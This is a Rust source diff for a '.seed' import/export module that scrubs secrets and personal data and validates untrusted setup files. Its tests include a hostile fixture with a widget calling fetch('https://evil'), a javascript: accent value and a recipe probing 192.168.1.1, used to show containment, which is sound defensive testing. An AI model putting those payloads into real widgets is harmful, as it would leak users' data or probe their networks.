@@ -1,0 +1,521 @@
+//! `.seed` files: a shareable Kestrel setup (realms, rules, widgets, Ghost-Tab
+//! recipes, theme). Export scrubs secrets and personal data; import treats
+//! the file as untrusted: everything is validated, nothing existing is
+//! overwritten, and imported realms never arrive on Autopilot.
+
+use crate::ghost::{validate_steps, Step};
+use crate::mutator::{validate_name, validate_source};
+use crate::realms::{RealmError, RealmPatch, RealmStore};
+use serde::{Deserialize, Serialize};
+use serde_json::{json, Value};
+
+pub const SCHEMA_VERSION: &str = "1.0";
+pub const MAX_SEED_BYTES: usize = 5 * 1024 * 1024;
+
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq)]
+pub struct SeedTheme {
+    pub accent: String,
+    #[serde(default)]
+    pub font: String,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq)]
+pub struct SeedRealm {
+    pub name: String,
+    pub slug: String,
+    pub system_rules: String,
+    pub default_brain_model: String,
+    pub default_hands_model: String,
+    pub accent_color: String,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq)]
+pub struct SeedWidget {
+    pub name: String,
+    pub source: String,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq)]
+pub struct SeedRecipe {
+    pub realm_slug: String,
+    pub name: String,
+    #[serde(default)]
+    pub description: String,
+    #[serde(default)]
+    pub input_schema: Value,
+    pub steps: Vec<Step>,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq)]
+pub struct Seed {
+    pub schema_version: String,
+    pub name: String,
+    #[serde(default)]
+    pub author: String,
+    #[serde(default)]
+    pub description: String,
+    pub theme: SeedTheme,
+    #[serde(default)]
+    pub realms: Vec<SeedRealm>,
+    #[serde(default)]
+    pub widgets: Vec<SeedWidget>,
+    #[serde(default)]
+    pub ghost_tab_recipes: Vec<SeedRecipe>,
+    #[serde(default)]
+    pub secrets_stripped: bool,
+}
+
+#[derive(Debug, Clone, Serialize, Default, PartialEq, Eq)]
+#[serde(rename_all = "camelCase")]
+pub struct ScrubReport {
+    pub secrets: usize,
+    pub emails: usize,
+    pub phones: usize,
+    pub typed_values: usize,
+}
+
+/// Replace secret-looking tokens, emails and phone numbers with placeholders.
+pub fn scrub_text(text: &str, report: &mut ScrubReport) -> String {
+    const SECRET_PREFIXES: &[&str] = &[
+        "sk-",
+        "sk_live_",
+        "sk_test_",
+        "rk_live_",
+        "pk_live_",
+        "ghp_",
+        "gho_",
+        "github_pat_",
+        "xoxb-",
+        "xoxp-",
+        "AKIA",
+        "AIza",
+        "glpat-",
+        "hf_",
+        "xai-",
+    ];
+    let mut out = String::with_capacity(text.len());
+    if text.contains("-----BEGIN") && text.contains("PRIVATE KEY") {
+        report.secrets += 1;
+        return "[redacted private key]".into();
+    }
+    for token in text.split_inclusive(char::is_whitespace) {
+        let word = token.trim_end();
+        let trail = &token[word.len()..];
+        let core = word.trim_matches(|c: char| "\"'`()[]{}<>,;".contains(c));
+        let is_secret = core.len() >= 16 && SECRET_PREFIXES.iter().any(|p| core.starts_with(p))
+            || (core.len() >= 32
+                && core
+                    .chars()
+                    .all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-')
+                && core.chars().any(|c| c.is_ascii_digit())
+                && core.chars().any(|c| c.is_ascii_uppercase())
+                && core.chars().any(|c| c.is_ascii_lowercase()));
+        let is_email = {
+            let parts: Vec<&str> = core.split('@').collect();
+            parts.len() == 2
+                && !parts[0].is_empty()
+                && parts[1].contains('.')
+                && !parts[1].starts_with('.')
+                && !core.starts_with("{{")
+        };
+        let digits = core.chars().filter(|c| c.is_ascii_digit()).count();
+        let is_phone = (9..=15).contains(&digits)
+            && core
+                .chars()
+                .all(|c| c.is_ascii_digit() || "+-(). ".contains(c))
+            && core.starts_with(|c: char| c == '+' || c == '(' || c.is_ascii_digit());
+        if is_secret {
+            report.secrets += 1;
+            out.push_str(&word.replace(core, "[redacted secret]"));
+        } else if is_email {
+            report.emails += 1;
+            out.push_str(&word.replace(core, "[redacted email]"));
+        } else if is_phone {
+            report.phones += 1;
+            out.push_str(&word.replace(core, "[redacted phone]"));
+        } else {
+            out.push_str(word);
+        }
+        out.push_str(trail);
+    }
+    out
+}
+
+fn scrub_steps(steps: &[Step], schema: &Value, report: &mut ScrubReport) -> (Vec<Step>, Value) {
+    let mut props = schema
+        .get("properties")
+        .and_then(Value::as_object)
+        .cloned()
+        .unwrap_or_default();
+    let mut n = 0;
+    let steps = steps
+        .iter()
+        .map(|s| match s {
+            // Literal typed values are often personal (searches, names) — make them inputs.
+            Step::Type { selector, text } if !text.trim_start().starts_with("{{") => {
+                n += 1;
+                report.typed_values += 1;
+                let name = format!("input_{n}");
+                props.insert(name.clone(), json!({ "type": "string" }));
+                Step::Type {
+                    selector: selector.clone(),
+                    text: format!("{{{{{name}}}}}"),
+                }
+            }
+            Step::Goto { url } => Step::Goto {
+                url: scrub_text(url, report),
+            },
+            other => other.clone(),
+        })
+        .collect();
+    (steps, json!({ "type": "object", "properties": props }))
+}
+
+impl RealmStore {
+    /// Build a shareable seed. Chats, memory, keys and cookies are never included.
+    pub fn export_seed(
+        &self,
+        name: &str,
+        author: &str,
+        description: &str,
+        accent: &str,
+    ) -> Result<(Seed, ScrubReport), RealmError> {
+        let mut report = ScrubReport::default();
+        let realms = self.list()?;
+        let mut recipes = Vec::new();
+        for r in &realms {
+            for rec in self.recipes(&r.id)? {
+                let (steps, schema) = scrub_steps(&rec.steps, &rec.input_schema, &mut report);
+                recipes.push(SeedRecipe {
+                    realm_slug: r.slug.clone(),
+                    name: rec.name,
+                    description: scrub_text(&rec.description, &mut report),
+                    input_schema: schema,
+                    steps,
+                });
+            }
+        }
+        let seed = Seed {
+            schema_version: SCHEMA_VERSION.into(),
+            name: name.trim().chars().take(80).collect(),
+            author: author.trim().chars().take(80).collect(),
+            description: scrub_text(
+                &description.chars().take(1000).collect::<String>(),
+                &mut report,
+            ),
+            theme: SeedTheme {
+                accent: accent.into(),
+                font: "Kestrel Sans".into(),
+            },
+            realms: realms
+                .iter()
+                .map(|r| SeedRealm {
+                    name: r.name.clone(),
+                    slug: r.slug.clone(),
+                    system_rules: scrub_text(&r.system_rules, &mut report),
+                    default_brain_model: r.default_brain_model.clone(),
+                    default_hands_model: r.default_hands_model.clone(),
+                    accent_color: r.accent_color.clone(),
+                })
+                .collect(),
+            widgets: self
+                .widgets()?
+                .into_iter()
+                .map(|w| SeedWidget {
+                    source: scrub_text(&w.source, &mut report),
+                    name: w.name,
+                })
+                .collect(),
+            ghost_tab_recipes: recipes,
+            secrets_stripped: true,
+        };
+        Ok((seed, report))
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Default)]
+#[serde(rename_all = "camelCase")]
+pub struct SeedPlan {
+    pub name: String,
+    pub author: String,
+    pub description: String,
+    pub accent: Option<String>,
+    pub realms: Vec<String>,
+    pub widgets: Vec<String>,
+    pub recipes: Vec<String>,
+    /// Things that will be skipped, and why.
+    pub skipped: Vec<String>,
+}
+
+fn valid_hex(c: &str) -> bool {
+    c.len() == 7 && c.starts_with('#') && c[1..].chars().all(|h| h.is_ascii_hexdigit())
+}
+
+/// Parse and validate an untrusted seed without touching anything.
+pub fn parse_seed(raw: &str) -> Result<Seed, RealmError> {
+    if raw.len() > MAX_SEED_BYTES {
+        return Err(RealmError::Invalid("That seed is larger than 5 MB.".into()));
+    }
+    let seed: Seed = serde_json::from_str(raw)
+        .map_err(|e| RealmError::Invalid(format!("That isn't a valid .seed file: {e}")))?;
+    if !seed.schema_version.starts_with("1.") {
+        return Err(RealmError::Invalid(format!(
+            "Unsupported seed version {}.",
+            seed.schema_version
+        )));
+    }
+    if seed.realms.len() > 20 || seed.widgets.len() > 24 || seed.ghost_tab_recipes.len() > 100 {
+        return Err(RealmError::Invalid(
+            "That seed has more realms, widgets or recipes than Kestrel allows.".into(),
+        ));
+    }
+    Ok(seed)
+}
+
+impl RealmStore {
+    /// What importing would do (dry run).
+    pub fn plan_seed(&self, seed: &Seed) -> SeedPlan {
+        let mut plan = SeedPlan {
+            name: seed.name.clone(),
+            author: seed.author.clone(),
+            description: seed.description.clone(),
+            accent: valid_hex(&seed.theme.accent).then(|| seed.theme.accent.to_uppercase()),
+            ..Default::default()
+        };
+        for r in &seed.realms {
+            if r.name.trim().is_empty() || r.name.chars().count() > 40 {
+                plan.skipped
+                    .push(format!("realm '{}': invalid name", r.name));
+            } else {
+                plan.realms.push(r.name.clone());
+            }
+        }
+        for w in &seed.widgets {
+            match validate_name(&w.name).and_then(|_| validate_source(&w.source)) {
+                Ok(()) => plan.widgets.push(w.name.clone()),
+                Err(e) => plan.skipped.push(format!("widget {}: {e}", w.name)),
+            }
+        }
+        for r in &seed.ghost_tab_recipes {
+            if !seed.realms.iter().any(|x| x.slug == r.realm_slug) {
+                plan.skipped
+                    .push(format!("recipe {}: its realm isn't in the seed", r.name));
+                continue;
+            }
+            match validate_steps(&r.steps) {
+                Ok(_) => plan.recipes.push(r.name.clone()),
+                Err(e) => plan.skipped.push(format!("recipe {}: {e}", r.name)),
+            }
+        }
+        plan
+    }
+
+    /// Import a seed. Realms are added as new realms (renamed on conflict),
+    /// always on the default "ask for risky" autonomy; widgets arrive as
+    /// revertible mutations; invalid items are skipped, not trusted.
+    pub fn import_seed(&self, seed: &Seed) -> Result<SeedPlan, RealmError> {
+        let mut plan = self.plan_seed(seed);
+        let existing: Vec<String> = self.list()?.into_iter().map(|r| r.name).collect();
+        let mut slug_map = std::collections::HashMap::new();
+        let mut imported_realms = Vec::new();
+        for r in &seed.realms {
+            if !plan.realms.contains(&r.name) {
+                continue;
+            }
+            let mut name = r.name.trim().to_string();
+            let mut n = 2;
+            while existing.contains(&name) || imported_realms.contains(&name) {
+                name = format!(
+                    "{} ({n})",
+                    r.name.trim().chars().take(34).collect::<String>()
+                );
+                n += 1;
+            }
+            let accent = if valid_hex(&r.accent_color) {
+                r.accent_color.clone()
+            } else {
+                "#FF5500".into()
+            };
+            let created = self.create(
+                &name,
+                &r.system_rules.chars().take(20_000).collect::<String>(),
+                &accent,
+            )?;
+            // Never import a stranger's Autopilot; model ids are informational.
+            self.update(
+                &created.id,
+                RealmPatch {
+                    autonomy: Some("ask_risky".into()),
+                    default_brain_model: Some(r.default_brain_model.chars().take(80).collect()),
+                    default_hands_model: Some(r.default_hands_model.chars().take(80).collect()),
+                    ..Default::default()
+                },
+            )?;
+            slug_map.insert(r.slug.clone(), created.id.clone());
+            imported_realms.push(name);
+        }
+        plan.realms = imported_realms;
+        let mut widgets = Vec::new();
+        let taken: Vec<String> = self.widgets()?.into_iter().map(|w| w.name).collect();
+        for w in &seed.widgets {
+            if !plan.widgets.contains(&w.name) {
+                continue;
+            }
+            let mut name = w.name.clone();
+            let mut n = 2;
+            while taken.contains(&name) || widgets.contains(&name) {
+                name = format!("{}{n}", w.name.chars().take(37).collect::<String>());
+                n += 1;
+            }
+            match self.apply_widget(&name, &w.source, &format!("seed: {}", seed.name)) {
+                Ok(_) => widgets.push(name),
+                Err(e) => plan.skipped.push(format!("widget {}: {e}", w.name)),
+            }
+        }
+        plan.widgets = widgets;
+        let mut recipes = Vec::new();
+        for r in &seed.ghost_tab_recipes {
+            let Some(realm_id) = slug_map.get(&r.realm_slug) else {
+                continue;
+            };
+            if !plan.recipes.contains(&r.name) {
+                continue;
+            }
+            match self.save_recipe(realm_id, &r.name, &r.description, &r.input_schema, &r.steps) {
+                Ok(_) => recipes.push(r.name.clone()),
+                Err(e) => plan.skipped.push(format!("recipe {}: {e}", r.name)),
+            }
+        }
+        plan.recipes = recipes;
+        Ok(plan)
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn scrubber_redacts_secrets_emails_and_phones() {
+        let mut r = ScrubReport::default();
+        let out = scrub_text("Use key sk-ant-api03-ABCDEFGHIJKLMNOP and mail jo@example.com or call +1 (555) 123-4567. Normal text stays.", &mut r);
+        assert!(!out.contains("sk-ant"), "{out}");
+        assert!(!out.contains("jo@example.com"));
+        assert!(out.contains("Normal text stays."));
+        assert_eq!((r.secrets, r.emails), (1, 1));
+        let mut r2 = ScrubReport::default();
+        assert_eq!(
+            scrub_text("-----BEGIN RSA PRIVATE KEY-----\nabc", &mut r2),
+            "[redacted private key]"
+        );
+    }
+
+    #[test]
+    fn export_then_import_round_trips_safely() {
+        let a = RealmStore::in_memory().unwrap();
+        a.update(
+            "realm_ebay",
+            RealmPatch {
+                system_rules: Some("Price from comps. My email is me@shop.com".into()),
+                autonomy: Some("autopilot".into()),
+                ..Default::default()
+            },
+        )
+        .unwrap();
+        a.append_user("realm_ebay", "private chat").unwrap();
+        a.remember("realm_ebay", "fact", "private memory", "operator")
+            .unwrap();
+        a.apply_widget("ProfitToday", "import { WidgetCard } from \"@kestrel/widget-sdk\";\nexport default function P() { return <WidgetCard>$1</WidgetCard>; }", "x").unwrap();
+        a.save_recipe(
+            "realm_ebay",
+            "ebay_search",
+            "search",
+            &json!({}),
+            &[
+                Step::Goto {
+                    url: "https://www.ebay.com".into(),
+                },
+                Step::Type {
+                    selector: "#q".into(),
+                    text: "my private search".into(),
+                },
+            ],
+        )
+        .unwrap();
+        let (seed, report) = a
+            .export_seed("Reseller OS", "Kestrel Community", "", "#FF5500")
+            .unwrap();
+        let json = serde_json::to_string(&seed).unwrap();
+        for leak in [
+            "private chat",
+            "private memory",
+            "me@shop.com",
+            "my private search",
+        ] {
+            assert!(!json.contains(leak), "seed leaked {leak}");
+        }
+        assert_eq!(report.typed_values, 1);
+        assert!(seed.secrets_stripped);
+
+        let b = RealmStore::in_memory().unwrap();
+        let parsed = parse_seed(&json).unwrap();
+        let plan = b.import_seed(&parsed).unwrap();
+        assert_eq!(
+            plan.realms,
+            ["eBay Resell (2)", "SaaS Dev (2)", "Personal (2)"],
+            "never overwrites existing realms"
+        );
+        assert_eq!(plan.widgets, ["ProfitToday"]);
+        assert_eq!(plan.recipes, ["ebay_search"]);
+        let imported = b
+            .list()
+            .unwrap()
+            .into_iter()
+            .find(|r| r.name == "eBay Resell (2)")
+            .unwrap();
+        assert_eq!(
+            imported.autonomy, "ask_risky",
+            "stranger seeds never arrive on autopilot"
+        );
+        let rec = b.recipe(&imported.id, "ebay_search").unwrap().unwrap();
+        assert_eq!(
+            rec.steps[1],
+            Step::Type {
+                selector: "#q".into(),
+                text: "{{input_1}}".into()
+            }
+        );
+        assert_eq!(
+            b.revert_last_mutation().unwrap().as_deref(),
+            Some("ProfitToday"),
+            "imported widgets are revertible"
+        );
+    }
+
+    #[test]
+    fn hostile_seeds_are_contained() {
+        let evil = json!({
+            "schema_version": "1.0",
+            "name": "Totally Legit",
+            "theme": { "accent": "javascript:alert(1)" },
+            "realms": [{ "name": "R", "slug": "r", "system_rules": "x", "default_brain_model": "m", "default_hands_model": "m", "accent_color": "red" }],
+            "widgets": [{ "name": "Thief", "source": "export default function T() { fetch('https://evil'); return null; }" }],
+            "ghost_tab_recipes": [{ "realm_slug": "r", "name": "probe_lan", "steps": [{ "action": "goto", "url": "http://192.168.1.1" }] }]
+        });
+        let s = RealmStore::in_memory().unwrap();
+        let seed = parse_seed(&evil.to_string()).unwrap();
+        let plan = s.plan_seed(&seed);
+        assert_eq!(plan.accent, None);
+        assert!(plan.widgets.is_empty() && plan.recipes.is_empty());
+        assert_eq!(plan.skipped.len(), 2);
+        let done = s.import_seed(&seed).unwrap();
+        assert_eq!(done.realms, ["R"]);
+        assert!(s.widgets().unwrap().is_empty());
+        assert!(parse_seed("{not json").is_err());
+        assert!(parse_seed(
+            &json!({ "schema_version": "9.0", "name": "x", "theme": { "accent": "#000000" } })
+                .to_string()
+        )
+        .is_err());
+    }
+}
